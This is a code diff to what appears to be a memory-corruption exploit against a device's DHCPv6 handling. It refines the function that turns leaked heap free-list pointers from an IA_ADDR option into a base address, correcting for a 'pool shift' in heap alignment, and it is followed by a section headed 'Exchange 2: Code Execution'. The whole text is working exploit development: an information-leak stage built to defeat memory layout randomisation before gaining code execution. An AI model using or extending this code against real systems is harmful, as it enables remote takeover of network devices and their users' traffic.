@@ -506,8 +506,6 @@ def extract_ia_addr(opts):
         pos += 4 + sl
     return None, 0, 0
 
-_leak_samples = []
-
 def derive_N(addr, pref, valid, fw):
     vprint(f'  [LEAK] Raw IA_ADDR bytes: {addr.hex()}')
     vprint(f'  [LEAK] Preferred lifetime (raw): 0x{pref:08x}  '
@@ -523,45 +521,27 @@ def derive_N(addr, pref, valid, fw):
 
     raw_N = bk - fw['buf_hdr']
     n_lo, n_hi = fw['n_range']
-    misalign = raw_N % fw['n_align']
+    pool_shift = raw_N % fw['n_align']
 
-    _leak_samples.append({
-        'fd': fd, 'bk': bk, 'raw_N': raw_N, 'misalign': misalign,
-        'fd_off_raw': fd - raw_N,
-    })
-    print(f'  [SAMPLE #{len(_leak_samples)}] bk=0x{bk:x} raw_N=0x{raw_N:x} '
-          f'misalign=0x{misalign:x} fd_off=0x{fd - raw_N:x}')
-
-    if len(_leak_samples) >= 2:
-        misaligns = [s['misalign'] for s in _leak_samples]
-        raw_ns = [s['raw_N'] for s in _leak_samples]
-        fd_offs = [s['fd_off_raw'] for s in _leak_samples]
-        print(f'  [ANALYSIS] misaligns: {[hex(m) for m in misaligns]}')
-        print(f'  [ANALYSIS] fd_offs:   {[hex(f) for f in fd_offs]}')
-        if len(set(misaligns)) == 1 and misaligns[0] != 0:
-            print(f'  [ANALYSIS] Consistent misalignment 0x{misaligns[0]:x} — '
-                  f'DHCP4 heap shift detected')
-        elif len(set(misaligns)) > 1:
-            print(f'  [ANALYSIS] Varying misalignment — heap layout is non-deterministic')
-
-    N = raw_N
-    if misalign != 0:
-        N = raw_N - misalign
-        vprint(f'  [LEAK] NOTE: unaligned leak 0x{raw_N:x}; snapped down to 0x{N:x}')
+    N = raw_N - pool_shift
+    if pool_shift != 0:
+        vprint(f'  [LEAK] Pool shift detected: 0x{pool_shift:x} '
+               f'(auto-IP DHCP4 allocations)')
 
     if not (n_lo <= N <= n_hi):
         vprint(f'  [LEAK] REJECT: N=0x{N:x} outside expected range '
                f'[0x{n_lo:x}, 0x{n_hi:x}]')
-        return None
+        return None, 0
 
     fd_off = fd - N
-    if not (fw['pool_start'] <= fd_off <= fw['pool_end']):
-        vprint(f'  [LEAK] REJECT: fd offset 0x{fd_off:x} outside pool range '
-               f'[0x{fw["pool_start"]:x}, 0x{fw["pool_end"]:x}]')
-        return None
+    if not (fw['pool_start'] + pool_shift <= fd_off <=
+            fw['pool_end'] + pool_shift):
+        vprint(f'  [LEAK] REJECT: fd offset 0x{fd_off:x} outside pool range')
+        return None, 0
 
-    vprint(f'  [LEAK] VALID: N=0x{N:x}  fd_off=0x{fd_off:x}')
-    return N
+    vprint(f'  [LEAK] VALID: N=0x{N:x}  fd_off=0x{fd_off:x}  '
+           f'pool_shift=0x{pool_shift:x}')
+    return N, pool_shift
 
 
 # ─── Exchange 2: Code Execution ───────────────────────────────────
